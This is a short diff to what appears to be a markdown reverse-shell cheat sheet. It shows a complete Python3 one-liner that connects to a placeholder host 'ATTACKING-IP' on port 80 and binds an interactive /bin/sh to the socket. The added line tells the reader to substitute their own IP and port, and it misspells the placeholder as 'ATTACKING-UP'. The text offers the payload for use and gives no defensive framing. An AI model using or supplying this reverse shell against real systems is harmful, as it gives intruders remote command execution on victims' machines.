@@ -16,3 +16,5 @@ Python3 is pretty standard on most Linux distros, so having this in your back po
 python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("ATTACKING-IP",80));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
 
 ```
+
+Once again, replace the ATTACKING-UP and the port next to it to what you actually want to use for your IP and port.
